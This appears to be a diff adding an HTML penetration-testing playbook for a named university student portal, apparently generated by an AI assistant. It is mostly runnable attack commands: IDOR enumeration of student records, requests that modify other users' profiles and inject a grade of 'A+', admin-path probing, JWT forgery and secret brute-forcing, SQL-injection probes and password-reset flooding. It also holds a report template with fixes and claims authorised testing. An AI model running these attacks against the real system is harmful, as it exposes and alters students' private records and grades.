+curl -s $TARGET/api/v1/invoices/$OTHERID -H "Authorization: Bearer $TOKEN1" | jq .
+curl -s $TARGET/api/v1/payments/$OTHERID -H "Authorization: Bearer $TOKEN1" | jq .
+curl -s $TARGET/api/v1/documents/$OTHERID -H "Authorization: Bearer $TOKEN1" | jq .
+curl -s $TARGET/api/v1/complaints/$OTHERID -H "Authorization: Bearer $TOKEN1" | jq .</div>
+        </div>
+        <div class="step">
+          <div class="step-label">Step 4: Mass IDOR scan for confirmed endpoint</div>
+          <div class="code-block"><span class="comment"># Once you confirm an IDOR endpoint, stop at 10 IDs — proof is enough</span>
+<span class="comment"># Replace /api/v1/students/ID with the confirmed vulnerable path</span>
+
+for id in $(seq 129700 129710); do
+  result=$(curl -s "$TARGET/api/v1/students/$id" \
+    -H "Authorization: Bearer $TOKEN1")
+  name=$(echo $result | jq -r '.name // .email // empty' 2>/dev/null)
+  if [ -n "$name" ]; then
+    echo "IDOR CONFIRMED: ID=$id → $name"
+  fi
+done
+
+<span class="comment"># STOP after confirming. Do not dump full database.</span></div>
+        </div>
+      </div>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-critical">CRITICAL</span> IDOR: PUT/PATCH — Can You Modify Other Users?</div>
+      <div class="phase-body">
+        <div class="step">
+          <div class="step-label">Attempt to update another user's profile</div>
+          <div class="code-block"><span class="comment"># Try updating OTHERID's profile with your token</span>
+curl -s -X PUT $TARGET/api/v1/users/$OTHERID \
+  -H "Authorization: Bearer $TOKEN1" \
+  -H "Content-Type: application/json" \
+  -d '{"phone":"00000000"}' | jq .
+
+curl -s -X PATCH $TARGET/api/v1/profile/$OTHERID \
+  -H "Authorization: Bearer $TOKEN1" \
+  -H "Content-Type: application/json" \
+  -d '{"bio":"test"}' | jq .
+
+<span class="comment"># CRITICAL VULNERABILITY if: 200 OK and data is updated</span></div>
+        </div>
+        <div class="step">
+          <div class="step-label">Attempt to inject a different user_id in request body</div>
+          <div class="code-block"><span class="comment"># Some APIs trust user_id from request body instead of the token</span>
+curl -s -X POST $TARGET/api/v1/profile/update \
+  -H "Authorization: Bearer $TOKEN1" \
+  -H "Content-Type: application/json" \
+  -d '{"user_id":'$OTHERID',"bio":"injected"}' | jq .
+
+curl -s -X POST $TARGET/api/v1/grades/submit \
+  -H "Authorization: Bearer $TOKEN1" \
+  -H "Content-Type: application/json" \
+  -d '{"student_id":'$OTHERID',"grade":"A+"}' | jq .</div>
+        </div>
+      </div>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-high">HIGH</span> Admin Privilege Escalation</div>
+      <div class="phase-body">
+        <div class="step">
+          <div class="step-label">Access admin-only endpoints with student token</div>
+          <div class="code-block"><span class="comment"># Try admin paths with your regular student token</span>
+ADMIN_PATHS=(
+  "/api/v1/admin/users"
+  "/api/v1/admin/students"
+  "/api/v1/admin/grades"
+  "/api/v1/admin/reports"
+  "/api/v1/admin/payments"
+  "/api/v1/admin/dashboard"
+  "/api/v1/admin/settings"
+  "/api/v1/admin/roles"
+  "/api/v1/admin/audit"
+  "/api/admin/users"
+  "/admin/api/users"
+)
+
+for path in "${ADMIN_PATHS[@]}"; do
+  code=$(curl -s -o /dev/null -w "%{http_code}" \
+    -H "Authorization: Bearer $TOKEN1" "$TARGET$path")
+  echo "$code  $path"
+done</div>
+        </div>
+        <div class="step">
+          <div class="step-label">Role escalation in JWT — manipulate the role claim</div>
+          <div class="code-block"><span class="comment"># Using jwt_tool to modify role field in JWT</span>
+python3 jwt_tool.py $TOKEN1 -T
+<span class="comment"># When prompted, change: "role":"student" → "role":"admin"</span>
+<span class="comment"># Tool will output a modified token (with broken sig)</span>
+
+<span class="comment"># Test if broken-sig modified token still works:</span>
+ADMIN_TOKEN="PASTE_MODIFIED_TOKEN_HERE"
+curl -s $TARGET/api/v1/admin/users \
+  -H "Authorization: Bearer $ADMIN_TOKEN" | jq .
+
+<span class="comment"># CRITICAL if: server accepts the forged role without verifying signature</span></div>
+        </div>
+        <div class="step">
+          <div class="step-label">Role manipulation in request body/parameter</div>
+          <div class="code-block"><span class="comment"># Try sending role=admin in update requests</span>
+curl -s -X PATCH $TARGET/api/v1/profile \
+  -H "Authorization: Bearer $TOKEN1" \
+  -H "Content-Type: application/json" \
+  -d '{"role":"admin","type":"admin","is_admin":true}' | jq .
+
+<span class="comment"># Check if subsequent requests return admin-level data</span>
+curl -s $TARGET/api/v1/profile \
+  -H "Authorization: Bearer $TOKEN1" | jq '.role,.type,.is_admin'</div>
+        </div>
+      </div>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-high">HIGH</span> IDOR in Query Parameters</div>
+      <div class="phase-body">
+        <div class="step">
+          <div class="step-label">Change user_id / student_id in query strings</div>
+          <div class="code-block"><span class="comment"># Some APIs pass ID as query param instead of URL path</span>
+curl -s "$TARGET/api/v1/grades?student_id=$OTHERID" \
+  -H "Authorization: Bearer $TOKEN1" | jq .
+
+curl -s "$TARGET/api/v1/attendance?user_id=$OTHERID" \
+  -H "Authorization: Bearer $TOKEN1" | jq .
+
+curl -s "$TARGET/api/v1/invoices?student_id=$OTHERID" \
+  -H "Authorization: Bearer $TOKEN1" | jq .
+
+curl -s "$TARGET/api/v1/results?roll=$OTHERID" \
+  -H "Authorization: Bearer $TOKEN1" | jq .
+
+<span class="comment"># Also try: id=, profile_id=, account_id=, uid=, studentId=</span></div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============================================================ -->
+  <!-- PHASE 6: DATA EXPOSURE -->
+  <!-- ============================================================ -->
+  <div class="section" id="phase6">
+    <div class="section-header">
+      <span class="section-num">06</span>
+      <h2>Sensitive Data Exposure</h2>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-high">HIGH</span> Analyze API Responses for Excess Data</div>
+      <div class="phase-body">
+        <div class="step">
+          <div class="step-label">Capture your own profile response and audit every field</div>
+          <div class="code-block">curl -s $TARGET/api/v1/profile \
+  -H "Authorization: Bearer $TOKEN1" | jq . > my_profile.json
+
+<span class="comment"># Check for fields that should NOT be exposed:</span>
+cat my_profile.json | jq '{
+  password: .password,
+  password_hash: .password_hash,
+  reset_token: .reset_token,
+  token: .token,
+  access_token: .access_token,
+  secret: .secret,
+  internal_id: .internal_id,
+  created_by: .created_by,
+  is_admin: .is_admin,
+  role: .role,
+  ssn: .ssn,
+  nid: .nid
+}'</div>
+        </div>
+        <div class="step">
+          <div class="step-label">Check list endpoints for data leakage</div>
+          <div class="code-block"><span class="comment"># List endpoints often return too many records or too many fields</span>
+curl -s "$TARGET/api/v1/students?limit=5" \
+  -H "Authorization: Bearer $TOKEN1" | jq .
+
+curl -s "$TARGET/api/v1/users?page=1" \
+  -H "Authorization: Bearer $TOKEN1" | jq .
+
+<span class="comment"># Red flags: other users' emails, phones, addresses, IDs in a list response</span></div>
+        </div>
+        <div class="step">
+          <div class="step-label">Search endpoints — can you search for other users?</div>
+          <div class="code-block">curl -s "$TARGET/api/v1/students/search?q=sultana" \
+  -H "Authorization: Bearer $TOKEN1" | jq .
+
+curl -s "$TARGET/api/v1/users/search?email=@students.diu.ac" \
+  -H "Authorization: Bearer $TOKEN1" | jq .
+
+<span class="comment"># VULNERABLE if: returns other students' personal data (name, email, phone, ID)</span></div>
+        </div>
+        <div class="step">
+          <div class="step-label">Database error exposure check</div>
+          <div class="code-block"><span class="comment"># Send malformed inputs to look for stack traces / SQL errors</span>
+curl -s "$TARGET/api/v1/students/abc'" \
+  -H "Authorization: Bearer $TOKEN1"
+
+curl -s "$TARGET/api/v1/grades/0" \
+  -H "Authorization: Bearer $TOKEN1"
+
+curl -s "$TARGET/api/v1/profile?id=1 OR 1=1" \
+  -H "Authorization: Bearer $TOKEN1"
+
+<span class="comment"># VULNERABLE if: SQL error, stack trace, or Laravel/Django/Express error page appears</span></div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============================================================ -->
+  <!-- PHASE 7: CORS & HEADERS -->
+  <!-- ============================================================ -->
+  <div class="section" id="phase7">
+    <div class="section-header">
+      <span class="section-num">07</span>
+      <h2>CORS &amp; Security Headers</h2>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-medium">MEDIUM</span> CORS Misconfiguration Tests</div>
+      <div class="phase-body">
+        <div class="step">
+          <div class="step-label">TEST: Does the server reflect any Origin?</div>
+          <div class="code-block"><span class="comment"># Test with a fake origin</span>
+curl -sI $TARGET/api/v1/profile \
+  -H "Authorization: Bearer $TOKEN1" \
+  -H "Origin: https://evil.com" \
+  | grep -i "access-control"
+
+<span class="comment"># VULNERABLE if response contains:</span>
+<span class="comment">#   Access-Control-Allow-Origin: https://evil.com</span>
+<span class="comment">#   Access-Control-Allow-Credentials: true</span>
+
+<span class="comment"># SAFE: Access-Control-Allow-Origin: https://students.diu.ac</span></div>
+        </div>
+        <div class="step">
+          <div class="step-label">TEST: Wildcard CORS</div>
+          <div class="code-block">curl -sI $TARGET/api/v1/profile \
+  -H "Authorization: Bearer $TOKEN1" \
+  | grep -i "access-control-allow-origin"
+
+<span class="comment"># VULNERABLE if: Access-Control-Allow-Origin: *</span>
+<span class="comment"># (especially dangerous if credentials are also allowed)</span></div>
+        </div>
+        <div class="step">
+          <div class="step-label">TEST: Null origin bypass</div>
+          <div class="code-block">curl -sI $TARGET/api/v1/profile \
+  -H "Authorization: Bearer $TOKEN1" \
+  -H "Origin: null" \
+  | grep -i "access-control"
+
+<span class="comment"># VULNERABLE if: Access-Control-Allow-Origin: null</span></div>
+        </div>
+        <div class="step">
+          <div class="step-label">Security Headers Audit</div>
+          <div class="code-block">curl -sI $TARGET | tee headers.txt
+
+<span class="comment"># Check for presence of each header:</span>
+echo "=== Security Header Audit ==="
+for header in \
+  "X-Frame-Options" \
+  "X-Content-Type-Options" \
+  "Content-Security-Policy" \
+  "Strict-Transport-Security" \
+  "Referrer-Policy" \
+  "Permissions-Policy" \
+  "X-XSS-Protection"; do
+  val=$(grep -i "$header" headers.txt)
+  if [ -z "$val" ]; then
+    echo "MISSING: $header"
+  else
+    echo "PRESENT: $val"
+  fi
+done</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============================================================ -->
+  <!-- PHASE 8: RATE LIMITING -->
+  <!-- ============================================================ -->
+  <div class="section" id="phase8">
+    <div class="section-header">
+      <span class="section-num">08</span>
+      <h2>Rate Limiting &amp; Abuse</h2>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-medium">MEDIUM</span> Rate Limit Tests</div>
+      <div class="phase-body">
+        <div class="step">
+          <div class="step-label">TEST: API endpoint enumeration rate limit</div>
+          <div class="code-block"><span class="comment"># Rapid requests — does the server throttle?</span>
+for i in $(seq 1 50); do
+  code=$(curl -s -o /dev/null -w "%{http_code}" \
+    -H "Authorization: Bearer $TOKEN1" \
+    "$TARGET/api/v1/students/$i")
+  echo "Req $i: $code"
+done
+
+<span class="comment"># VULNERABLE if: all return 200 with no 429 or throttling</span></div>
+        </div>
+        <div class="step">
+          <div class="step-label">TEST: OTP / reset endpoint rate limit</div>
+          <div class="code-block">for i in $(seq 1 10); do
+  code=$(curl -s -o /dev/null -w "%{http_code}" \
+    -X POST $TARGET/api/auth/forgot-password \
+    -H "Content-Type: application/json" \
+    -d '{"email":"'$EMAIL1'"}')
+  echo "Attempt $i: HTTP $code"
+done
+
+<span class="comment"># VULNERABLE if: always 200, no rate limit, could flood victim's inbox</span></div>
+        </div>
+        <div class="step">
+          <div class="step-label">TEST: Search scraping risk</div>
+          <div class="code-block"><span class="comment"># Rapid search requests</span>
+for letter in a b c d e f; do
+  curl -s "$TARGET/api/v1/students/search?q=$letter" \
+    -H "Authorization: Bearer $TOKEN1" | jq 'length' &
+done
+wait</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============================================================ -->
+  <!-- PHASE 9: FILE STORAGE -->
+  <!-- ============================================================ -->
+  <div class="section" id="phase9">
+    <div class="section-header">
+      <span class="section-num">09</span>
+      <h2>File &amp; Storage Exposure</h2>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-high">HIGH</span> File Access Tests</div>
+      <div class="phase-body">
+        <div class="step">
+          <div class="step-label">Step 1: Find any file URLs from API responses</div>
+          <div class="code-block"><span class="comment"># Look for URLs in all API responses</span>
+curl -s $TARGET/api/v1/profile \
+  -H "Authorization: Bearer $TOKEN1" \
+  | jq . | grep -oP 'https?://[^"]*\.(pdf|png|jpg|doc|docx|csv|xlsx)'
+
+curl -s $TARGET/api/v1/documents \
+  -H "Authorization: Bearer $TOKEN1" \
+  | jq . | grep -oP 'https?://[^"]*'</div>
+        </div>
+        <div class="step">
+          <div class="step-label">Step 2: Access file URLs without authentication</div>
+          <div class="code-block"><span class="comment"># Take any file URL returned by the API and test without token</span>
+FILE_URL="PASTE_FILE_URL_HERE"
+
+<span class="comment"># Test 1: No auth</span>
+curl -sI "$FILE_URL"
+
+<span class="comment"># Test 2: Modify ID in filename (IDOR in file path)</span>
+<span class="comment"># e.g. /uploads/students/129724/transcript.pdf → /uploads/students/129723/transcript.pdf</span></div>
+        </div>
+        <div class="step">
+          <div class="step-label">Step 3: Common storage paths</div>
+          <div class="code-block">for path in /uploads /files /documents /storage /media \
+  /uploads/students /uploads/documents /static/uploads; do
+  code=$(curl -s -o /dev/null -w "%{http_code}" "$TARGET$path/")
+  echo "$code  $TARGET$path/"
+done</div>
+        </div>
+        <div class="step">
+          <div class="step-label">Step 4: Supabase / Firebase detection</div>
+          <div class="code-block"><span class="comment"># Check JS source for Supabase URL or Firebase config</span>
+curl -s $TARGET | grep -oP 'supabase\.co[^"]*|firebaseio\.com[^"]*|s3\.amazonaws\.com[^"]*'
+
+<span class="comment"># If Supabase found, test storage bucket directly:</span>
+<span class="comment"># https://[project].supabase.co/storage/v1/object/public/[bucket]/[path]</span></div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============================================================ -->
+  <!-- PHASE 10: HTTP METHOD ABUSE -->
+  <!-- ============================================================ -->
+  <div class="section" id="phase10">
+    <div class="section-header">
+      <span class="section-num">10</span>
+      <h2>HTTP Method Abuse</h2>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-medium">MEDIUM</span> Test Every Method on Every Endpoint</div>
+      <div class="phase-body">
+        <div class="step">
+          <div class="step-label">Method abuse script — run against each discovered endpoint</div>
+          <div class="code-block">ENDPOINT="$TARGET/api/v1/profile"
+
+for method in GET POST PUT PATCH DELETE OPTIONS HEAD TRACE; do
+  code=$(curl -s -o /dev/null -w "%{http_code}" \
+    -X $method "$ENDPOINT" \
+    -H "Authorization: Bearer $TOKEN1" \
+    -H "Content-Type: application/json" \
+    -d '{}')
+  echo "$method  →  HTTP $code"
+done</div>
+        </div>
+        <div class="step">
+          <div class="step-label">What to look for</div>
+          <div class="code-block"><span class="comment"># Dangerous results:</span>
+<span class="comment">#   DELETE on a profile endpoint → could delete accounts</span>
+<span class="comment">#   PUT on read-only endpoint → could overwrite data</span>
+<span class="comment">#   TRACE enabled → reflects headers (token theft via XSS)</span>
+<span class="comment">#   OPTIONS returns all methods without restriction</span>
+<span class="comment">#   405 Method Not Allowed but body contains data → leak</span></div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============================================================ -->
+  <!-- PHASE 11: SESSION & JWT -->
+  <!-- ============================================================ -->
+  <div class="section" id="phase11">
+    <div class="section-header">
+      <span class="section-num">11</span>
+      <h2>JWT &amp; Session Deep Dive</h2>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-critical">CRITICAL</span> Full JWT Attack Checklist</div>
+      <div class="phase-body">
+        <div class="table-wrap">
+          <table>
+            <tr>
+              <th>Attack</th>
+              <th>Command</th>
+              <th>Vulnerable If</th>
+            </tr>
+            <tr>
+              <td>Algorithm: none</td>
+              <td><code style="font-family:monospace;font-size:12px">python3 jwt_tool.py $TOKEN1 -X a</code></td>
+              <td>Server accepts unsigned token</td>
+            </tr>
+            <tr>
+              <td>HS256 → RS256 key confusion</td>
+              <td><code style="font-family:monospace;font-size:12px">python3 jwt_tool.py $TOKEN1 -X k -pk public.pem</code></td>
+              <td>Server accepts HMAC sig with public key</td>
+            </tr>
+            <tr>
+              <td>Role claim tampering</td>
+              <td>Tamper role field, test modified token</td>
+              <td>Server accepts tampered claims</td>
+            </tr>
+            <tr>
+              <td>User ID manipulation</td>
+              <td>Change sub/user_id in payload</td>
+              <td>Server uses body claim not signature</td>
+            </tr>
+            <tr>
+              <td>Expired token still works</td>
+              <td>Use old token from 24h+ ago</td>
+              <td>No exp validation server-side</td>
+            </tr>
+            <tr>
+              <td>Weak secret brute-force</td>
+              <td><code style="font-family:monospace;font-size:12px">python3 jwt_tool.py $TOKEN1 -C -d wordlist.txt</code></td>
+              <td>Secret found in dictionary</td>
+            </tr>
+          </table>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============================================================ -->
+  <!-- PHASE 12: REPORT -->
+  <!-- ============================================================ -->
+  <div class="section" id="phase12">
+    <div class="section-header">
+      <span class="section-num">12</span>
+      <h2>Report Template — Fill In As You Test</h2>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-info">REPORT</span> API Inventory Table (fill in)</div>
+      <div class="phase-body">
+        <div class="table-wrap">
+          <table>
+            <tr>
+              <th>Method</th><th>Endpoint</th><th>Auth Required?</th><th>Role?</th><th>Data Returned</th><th>Risk</th><th>Notes</th>
+            </tr>
+            <tr>
+              <td>GET</td><td>/api/v1/profile</td><td>[ ]</td><td>Student</td><td>User profile</td><td>—</td><td></td>
+            </tr>
+            <tr>
+              <td>GET</td><td>/api/v1/grades</td><td>[ ]</td><td>—</td><td>—</td><td>—</td><td></td>
+            </tr>
+            <tr>
+              <td>POST</td><td>/api/v1/login</td><td>[ ]</td><td>None</td><td>Token</td><td>—</td><td></td>
+            </tr>
+          </table>
+        </div>
+      </div>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-critical">REPORT</span> Finding Template (copy for each vulnerability)</div>
+      <div class="phase-body">
+        <div class="code-block">### Finding: [CLEAR TITLE — e.g., IDOR on /api/v1/grades Exposes Other Students' Results]
+
+- Severity:        [ CRITICAL / HIGH / MEDIUM / LOW ]
+- Endpoint:        GET /api/v1/grades/{id}
+- Type:            IDOR / Broken Object Level Authorization
+- Required Acct:   Any authenticated student account
+- Attack:          Replace {id} with another student's numeric ID
+
+Evidence:
+  Request:
+    GET /api/v1/grades/129723 HTTP/1.1
+    Authorization: Bearer [student A's token]
+
+  Response (HTTP 200):
+    { "student_id": 129723, "name": "...", "grade": "B+" }
+
+- Exposed Data:    Student name, grades, course results
+- Business Impact: Student A can read/access Student B's academic record
+- Root Cause:      Backend does not verify that the requested ID matches the token owner
+- Fix:             Compare token's user_id claim to requested resource owner before returning data
+- Priority:        P1 — Fix immediately</div>
+      </div>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-info">REPORT</span> Security Checklist</div>
+      <div class="phase-body">
+        <div class="table-wrap">
+          <table>
+            <tr><th>Control</th><th>Status</th><th>Evidence</th></tr>
+            <tr><td>API requires authentication</td><td>[ ] Pass / [ ] Fail</td><td></td></tr>
+            <tr><td>API checks object ownership (IDOR protection)</td><td>[ ] Pass / [ ] Fail</td><td></td></tr>
+            <tr><td>Admin APIs block normal users</td><td>[ ] Pass / [ ] Fail</td><td></td></tr>
+            <tr><td>Private files require auth</td><td>[ ] Pass / [ ] Fail</td><td></td></tr>
+            <tr><td>Tokens expire properly</td><td>[ ] Pass / [ ] Fail</td><td></td></tr>
+            <tr><td>Logout invalidates session server-side</td><td>[ ] Pass / [ ] Fail</td><td></td></tr>
+            <tr><td>Rate limiting on login</td><td>[ ] Pass / [ ] Fail</td><td></td></tr>
+            <tr><td>CORS is restricted to own domain</td><td>[ ] Pass / [ ] Fail</td><td></td></tr>
+            <tr><td>No sensitive data over-returned</td><td>[ ] Pass / [ ] Fail</td><td></td></tr>
+            <tr><td>Error messages are generic</td><td>[ ] Pass / [ ] Fail</td><td></td></tr>
+            <tr><td>HttpOnly + Secure cookie flags</td><td>[ ] Pass / [ ] Fail</td><td></td></tr>
+            <tr><td>Security headers present</td><td>[ ] Pass / [ ] Fail</td><td></td></tr>
+            <tr><td>JWT signature verified server-side</td><td>[ ] Pass / [ ] Fail</td><td></td></tr>
+            <tr><td>Password reset tokens single-use</td><td>[ ] Pass / [ ] Fail</td><td></td></tr>
+          </table>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- QUICK REFERENCE -->
+  <hr class="divider">
+  <div class="section">
+    <div class="section-header">
+      <span class="section-num">REF</span>
+      <h2>Quick Reference — Most Important Commands</h2>
+    </div>
+    <div class="phase-card">
+      <div class="phase-body">
+        <div class="table-wrap">
+          <table>
+            <tr><th>Test</th><th>Command</th><th>Look For</th></tr>
+            <tr>
+              <td>Unauthenticated API access</td>
+              <td><code style="font-family:monospace;font-size:12px">curl -s $TARGET/api/v1/profile | jq .</code></td>
+              <td>Data returned without token</td>
+            </tr>
+            <tr>
+              <td>IDOR — other user's profile</td>
+              <td><code style="font-family:monospace;font-size:12px">curl -s $TARGET/api/v1/profile/$OTHERID -H "Auth..."</code></td>
+              <td>200 + another user's data</td>
+            </tr>
+            <tr>
+              <td>Token after logout</td>
+              <td>Logout → reuse saved token</td>
+              <td>200 = token not invalidated</td>
+            </tr>
+            <tr>
+              <td>JWT alg:none</td>
+              <td><code style="font-family:monospace;font-size:12px">python3 jwt_tool.py $TOKEN1 -X a</code></td>
+              <td>Server accepts unsigned JWT</td>
+            </tr>
+            <tr>
+              <td>Admin endpoint access</td>
+              <td><code style="font-family:monospace;font-size:12px">curl $TARGET/api/v1/admin/users -H "Auth..."</code></td>
+              <td>200 with user list</td>
+            </tr>
+            <tr>
+              <td>CORS reflection</td>
+              <td><code style="font-family:monospace;font-size:12px">curl -H "Origin: https://evil.com" ...</code></td>
+              <td>evil.com reflected in ACAO header</td>
+            </tr>
+            <tr>
+              <td>Security headers</td>
+              <td><code style="font-family:monospace;font-size:12px">curl -sI $TARGET | grep -i x-frame</code></td>
+              <td>Missing = clickjacking risk</td>
+            </tr>
+            <tr>
+              <td>SQL error injection</td>
+              <td><code style="font-family:monospace;font-size:12px">curl $TARGET/api/v1/students/1'</code></td>
+              <td>SQL error in response</td>
+            </tr>
+          </table>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="note note-info" style="margin-bottom:40px;">
+    <span class="note-icon">📋</span>
+    <div><strong>After Testing:</strong> Paste your raw API responses here (in Claude chat) and I will analyze them for vulnerabilities, write your report findings, calculate severity, and give exact fix recommendations for developers.</div>
+  </div>
+
+</div>
+
+<footer>
+  Security Audit Instruction Sheet &nbsp;|&nbsp; Authorized Testing Only &nbsp;|&nbsp; Target: students.diu.ac &nbsp;|&nbsp; Generated for ethical penetration testing use
+</footer>
+
+</body>
+</html>
